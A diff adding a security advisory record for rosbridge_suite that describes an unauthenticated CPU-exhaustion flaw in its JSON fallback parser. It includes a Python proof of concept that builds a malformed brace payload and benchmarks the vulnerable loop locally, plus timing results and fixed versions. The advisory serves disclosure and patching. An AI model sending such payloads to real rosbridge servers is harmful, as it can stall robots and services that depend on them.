@@ -1,0 +1,380 @@
+{
+  "schema_version": "1.6.0",
+  "id": "GHSA-w7c6-86jx-xr89",
+  "modified": "2026-12-04T13:30:51Z",
+  "published": "2026-12-04T13:30:51Z",
+  "summary": "`Protocol.incoming()` JSON fallback has O(n³) CPU cost on malformed input",
+  "details": "### Summary\r\n`rosbridge_library.protocol.Protocol.incoming()` falls back to a nested bracket scan when `json.loads(buffer)` fails. The fallback iterates over every `{` and every `}` in the buffer, calling `json.loads` on each candidate substring. For a buffer with `n` opening braces and `n` closing braces this is O(n²) `json.loads` calls, each performing an O(n) string slice - O(n³) total work. A 14 KB malformed frame consumes ~200 seconds of CPU. The path is unauthenticated on the default WebSocket transport.\r\n\r\n\r\n### Details\r\nVulnerable code path in `rosbridge_library/src/rosbridge_library/protocol.py`:\r\n\r\n```python\r\ntry:\r\n    msg = json.loads(buffer)\r\n    ...\r\nexcept:\r\n    opening_brackets = [i for i, c in enumerate(buffer) if c == \"{\"]\r\n    closing_brackets = [i for i, c in enumerate(buffer) if c == \"}\"]\r\n    for start in opening_brackets:\r\n        for end in closing_brackets:\r\n            try:\r\n                msg = json.loads(buffer[start:end + 1])\r\n                ...\r\n            except:\r\n                pass\r\n```\r\nEvery inner iteration constructs a new str via buffer[start:end+1] before json.loads rejects it. Both the number of iterations and the per-iteration cost scale with the size of the input, giving O(n³) aggregate.\r\n\r\n<!-- The fallback was made harder to reach by PR #1199 (March 2026), which fixed a binary-WebSocket path that produced a str(b'...') prefix and forced every message through the fallback. PR #1199 did not remove the fallback; its description states: \"The bracket-scanning fallback is still there for TCP fragmentation, it just stops being the hot path for every binary WebSocket message.\" This report concerns the loop itself, not the binary-frame bug that PR #1199 fixed. -->\r\n\r\n### PoC\r\n```python\r\n#!/usr/bin/env python3\r\n\r\nimport json\r\nimport math\r\nimport statistics\r\nimport time\r\n\r\n\r\ndef vulnerable_fallback(buffer: str):\r\n    \"\"\"\r\n    Reproduce the current rosbridge Protocol.incoming() fallback:\r\n\r\n        opening_brackets = [...]\r\n        closing_brackets = [...]\r\n\r\n        for start in opening_brackets:\r\n            for end in closing_brackets:\r\n                try:\r\n                    json.loads(buffer[start:end + 1])\r\n                except Exception:\r\n                    pass\r\n\r\n    We deliberately provide JSON which cannot produce a valid message,\r\n    so the nested loops have to exhaust their candidates.\r\n    \"\"\"\r\n\r\n    opening_brackets = [\r\n        i for i, letter in enumerate(buffer)\r\n        if letter == \"{\"\r\n    ]\r\n\r\n    closing_brackets = [\r\n        i for i, letter in enumerate(buffer)\r\n        if letter == \"}\"\r\n    ]\r\n\r\n    attempts = 0\r\n\r\n    for start in opening_brackets:\r\n        for end in closing_brackets:\r\n            attempts += 1\r\n\r\n            try:\r\n                msg = json.loads(buffer[start:end + 1])\r\n\r\n                if isinstance(msg, dict) and msg.get(\"op\") is not None:\r\n                    return attempts\r\n\r\n            except Exception:\r\n                pass\r\n\r\n    return attempts\r\n\r\n\r\ndef build_input(n: int) -> str:\r\n    \"\"\"\r\n    Prevent any candidate substring from being valid JSON.\r\n\r\n    Every opening brace is followed by a syntactically incomplete\r\n    JSON object fragment, so the fallback keeps trying candidates.\r\n    \"\"\"\r\n\r\n    return '{\"x\":' * n + '}' * n\r\n\r\n\r\ndef benchmark(n: int, repeats: int = 3):\r\n    data = build_input(n)\r\n\r\n    times = []\r\n    attempts = None\r\n\r\n    for _ in range(repeats):\r\n        t0 = time.perf_counter()\r\n\r\n        result = vulnerable_fallback(data)\r\n\r\n        elapsed = time.perf_counter() - t0\r\n\r\n        times.append(elapsed)\r\n        attempts = result\r\n\r\n    return (\r\n        len(data),\r\n        attempts,\r\n        statistics.median(times),\r\n    )\r\n\r\n\r\ndef main():\r\n    print(\"=== rosbridge JSON fallback complexity PoC ===\")\r\n    print()\r\n\r\n    sizes = [\r\n        50,\r\n        100,\r\n        200,\r\n        400,\r\n        800,\r\n        1200,\r\n        1600,\r\n        2400,\r\n    ]\r\n\r\n    results = []\r\n\r\n    print(\r\n        f\"{'n':>8} \"\r\n        f\"{'bytes':>10} \"\r\n        f\"{'attempts':>14} \"\r\n        f\"{'median(s)':>12}\"\r\n    )\r\n    print(\"-\" * 52)\r\n\r\n    for n in sizes:\r\n        size, attempts, elapsed = benchmark(n)\r\n\r\n        print(\r\n            f\"{n:>8} \"\r\n            f\"{size:>10} \"\r\n            f\"{attempts:>14,} \"\r\n            f\"{elapsed:>12.6f}\"\r\n        )\r\n\r\n        results.append((n, elapsed))\r\n\r\n    print()\r\n    print(\"Local scaling exponent:\")\r\n\r\n    for (n1, t1), (n2, t2) in zip(\r\n        results,\r\n        results[1:],\r\n    ):\r\n        if t1 > 0 and t2 > 0:\r\n            k = math.log(t2 / t1) / math.log(n2 / n1)\r\n            print(\r\n                f\"{n1:>5} -> {n2:<5}: k={k:.3f}\"\r\n            )\r\n\r\n\r\nif __name__ == \"__main__\":\r\n    main()\r\n```\r\nFor a buffer with n opening braces and n closing braces, this performs n²\r\ncalls to json.loads().\r\n\r\nEach call also slices buffer[start:end + 1], which is a full string copy\r\n--> so the aggregate cost is worse than quadratic.\r\n\r\n\r\nI measured the fallback in isolation with a buffer of n balanced brace\r\npairs that contains no valid JSON substring, so every inner json.loads()\r\ncall fails and the full loop runs:\r\n\r\n```text\r\n       n      bytes       attempts    median(s)\r\n----------------------------------------------------\r\n      50        300          2,500     0.012958\r\n     100        600         10,000     0.047005\r\n     200       1200         40,000     0.284308\r\n     400       2400        160,000     0.974249\r\n     800       4800        640,000     7.461380\r\n    1200       7200      1,440,000    25.122452\r\n    1600       9600      2,560,000    58.779579\r\n    2400      14400      5,760,000   200.800991\r\n\r\nLocal scaling exponent (largest intervals):\r\n   800 -> 1200 : k=2.994\r\n  1200 -> 1600 : k=2.955\r\n  1600 -> 2400 : k=3.030\r\nThe exponent of ~3.0 is consistent with the nested loop plus per-iteration\r\nslice: O(n²) iterations, each costing O(n) for the slice copy.\r\n```\r\n\r\n### Impact\r\n\r\nAn unauthenticated client with network access to the rosbridge WebSocket (default port 9090) can send a single malformed frame and force the server to spend seconds to minutes of CPU inside incoming(). The rosbridge process is single-threaded for message dispatch, so during that window no other client message is processed and no ROS topic publication or service call is dispatched. A handful of concurrent connections saturate the process.\r\n\r\nBecause the fallback is executed before any validation of the message content, no valid ROS operation is required. The only precondition is that the frame does not parse as JSON - trivial to arrange.\r\n\r\n### References\r\nhttps://www.openwall.com/lists/oss-security/2026/09/14/28",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosapi"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosapi_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_library"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_server"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_suite"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    },
+    {
+      "package": {
+        "ecosystem": "ROS:rolling",
+        "name": "rosbridge_test_msgs"
+      },
+      "ranges": [
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "4.0.0"
+            },
+            {
+              "fixed": "4.3.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "3.0.0"
+            },
+            {
+              "fixed": "3.4.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "2.1.0"
+            },
+            {
+              "fixed": "2.8.0"
+            }
+          ]
+        },
+        {
+          "type": "ECOSYSTEM",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "2.0.9"
+            }
+          ]
+        }
+      ]
+    }
+  ],
+  "references": [
+    {
+      "type": "ADVISORY",
+      "url": "https://github.com/RobotWebTools/rosbridge_suite/security/advisories/GHSA-w7c6-86jx-xr89"
+    }
+  ]
+}
